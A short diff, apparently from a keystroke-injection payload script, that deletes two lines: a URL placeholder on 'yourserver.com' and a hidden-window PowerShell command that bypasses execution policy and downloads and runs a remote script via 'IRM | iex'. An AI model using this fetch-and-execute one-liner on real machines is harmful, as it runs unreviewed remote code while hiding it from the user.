@@ -1,2 +1,0 @@
-DEFINE #SCRIPTURL https://yourserver.com/rawfile/Global-Powershell-Logging.ps1
-STRING powershell -Ep Bypass -W H -C IRM #SCRIPTURL | iex
